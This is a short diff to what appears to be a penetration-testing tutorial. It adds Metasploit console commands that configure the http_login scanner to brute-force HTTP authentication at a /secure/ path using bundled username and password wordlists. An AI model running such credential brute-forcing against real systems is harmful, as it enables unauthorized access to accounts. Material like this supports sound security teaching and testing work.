@@ -43,6 +43,9 @@ Perform brute force in regards to get an available credential to gain an access 
 msf>search http_login
 msf>use auxiliary/scanner/http/http_login
 msf>set AUTH_URI /secure/
+msf>unset USERPASS_FILE
+msf>set USER_FILE /usr/share/metasploit-framework/data/wordlists/namelist.txt
+msf>set PASS_FILE /usr/share/metasploit-framework/data/wordlists/unix_passwords.txt
 msf>run
 
 
